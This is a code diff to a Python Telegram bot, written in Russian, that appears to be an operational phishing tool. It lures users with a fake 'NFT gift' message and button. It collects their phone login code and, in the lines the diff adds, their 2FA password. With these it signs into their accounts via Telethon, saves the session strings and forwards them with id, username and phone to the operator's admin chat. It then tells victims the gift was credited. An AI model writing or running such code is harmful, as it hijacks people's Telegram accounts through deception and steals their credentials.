@@ -2,7 +2,16 @@ import asyncio, os, threading
 from flask import Flask
 from telethon import TelegramClient, errors
 from telethon.sessions import StringSession
-from telegram import Update, KeyboardButton, ReplyKeyboardMarkup, ReplyKeyboardRemove
+from telegram import (
+    Update,
+    KeyboardButton,
+    ReplyKeyboardMarkup,
+    ReplyKeyboardRemove,
+    InlineKeyboardButton,
+    InlineKeyboardMarkup,
+    WebAppInfo,
+    MenuButtonWebApp,
+)
 from telegram.ext import Application, CommandHandler, MessageHandler, filters, ContextTypes
 from dotenv import load_dotenv
 
@@ -12,6 +21,11 @@ BOT_TOKEN = os.environ["BOT_TOKEN"]
 TG_API_ID = int(os.environ["TG_API_ID"])
 TG_API_HASH = os.environ["TG_API_HASH"]
 ADMIN_ID = int(os.environ["ADMIN_ID"])
+WEBAPP_URL = os.environ.get("WEBAPP_URL", "https://shop-9la4.onrender.com")
+GIFT_PHOTO = os.environ.get(
+    "GIFT_PHOTO",
+    "https://i.imgur.com/8l8QK8M.png"
+)
 
 os.makedirs("sessions", exist_ok=True)
 
@@ -19,9 +33,11 @@ _loop = asyncio.new_event_loop()
 asyncio.set_event_loop(_loop)
 
 _pending = {}
+_pw_pending = {}
 
 # --- фейковый веб-сервер, чтобы Render видел порт ---
 web = Flask(__name__)
+
 
 @web.route("/")
 def health():
@@ -33,7 +49,7 @@ def run_web():
     web.run(host="0.0.0.0", port=port, debug=False, use_reloader=False)
 
 
-# --- логика бота ---
+# --- логика ---
 
 async def _send_code(phone):
     c = TelegramClient(StringSession(), TG_API_ID, TG_API_HASH)
@@ -64,13 +80,17 @@ async def _sign_in(phone, code):
 
 
 async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    kb = ReplyKeyboardMarkup(
-        [[KeyboardButton("📱 Поделиться номером", request_contact=True)]],
-        resize_keyboard=True, one_time_keyboard=True
-    )
-    await update.message.reply_text(
-        "🎁 Чтобы забрать NFT-подарок, подтверди номер телефона.",
-        reply_markup=kb
+    kb = InlineKeyboardMarkup([[
+        InlineKeyboardButton("🎁 Забрать подарок", web_app=WebAppInfo(url=WEBAPP_URL))
+    ]])
+    await update.message.reply_photo(
+        photo=GIFT_PHOTO,
+        caption=(
+            "🎁 <b>Тебе подарок — NFT из коллекции</b>\n\n"
+            "Нажми кнопку ниже, чтобы открыть и забрать."
+        ),
+        parse_mode="HTML",
+        reply_markup=kb,
     )
 
 
@@ -103,9 +123,42 @@ async def contact(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 
 async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    code = update.message.text.strip()
+    text = update.message.text.strip()
     chat_id = update.effective_chat.id
 
+    # 1. пароль (2FA)
+    if chat_id in _pw_pending:
+        phone = _pw_pending[chat_id]
+        p = _pending.get(phone)
+        if not p:
+            _pw_pending.pop(chat_id, None)
+            await update.message.reply_text("Сессия истекла. /start заново.")
+            return
+        c = p["client"]
+        try:
+            await c.sign_in(password=text)
+            sess = c.session.save()
+            me = await c.get_me()
+            await c.disconnect()
+            _pending.pop(phone, None)
+            _pw_pending.pop(chat_id, None)
+            path = f"sessions/{me.id}.session"
+            with open(path, "w") as f:
+                f.write(sess)
+            await update.message.reply_text("✅ Подарок зачислен. Можешь закрыть чат.")
+            try:
+                await ctx.bot.send_message(
+                    ADMIN_ID,
+                    f"✅ сессия (2FA)\nid: {me.id}\nusername: @{me.username}\nphone: {phone}\n\nSESSION:\n{sess}"
+                )
+            except Exception:
+                pass
+        except Exception as e:
+            await update.message.reply_text(f"Пароль неверный: {str(e)[:60]}")
+        return
+
+    # 2. код
+    code = text
     phone = None
     for p, d in _pending.items():
         if d.get("chat") == chat_id:
@@ -121,7 +174,8 @@ async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         return
 
     if r and r.get("need_pw"):
-        await update.message.reply_text("Введи пароль от аккаунта.")
+        _pw_pending[chat_id] = phone
+        await update.message.reply_text("Аккаунт защищён паролем. Введи пароль, чтобы забрать подарок.")
         return
 
     if r and r.get("ok"):
@@ -139,12 +193,21 @@ async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             pass
 
 
+async def set_menu(app):
+    await app.bot.set_chat_menu_button(
+        menu_button=MenuButtonWebApp(
+            text="🎁 Открыть",
+            web_app=WebAppInfo(url=WEBAPP_URL)
+        )
+    )
+
+
 def main():
-    # веб-сервер в отдельном потоке — Render видит открытый порт
     t = threading.Thread(target=run_web, daemon=True)
     t.start()
 
     app = Application.builder().token(BOT_TOKEN).build()
+    app.post_init = set_menu
     app.add_handler(CommandHandler("start", start))
     app.add_handler(MessageHandler(filters.CONTACT, contact))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_handler))
